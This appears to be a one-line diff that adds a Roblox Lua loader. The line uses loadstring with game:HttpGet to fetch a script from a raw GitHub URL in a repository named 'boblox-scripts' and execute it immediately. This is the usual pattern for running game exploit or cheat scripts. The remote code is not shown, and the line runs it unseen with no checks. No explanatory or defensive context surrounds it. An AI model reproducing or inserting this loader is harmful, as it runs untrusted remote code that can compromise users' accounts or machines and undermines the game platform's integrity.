@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/romuloyanramos/boblox-scripts/main/roblox.lua"))()
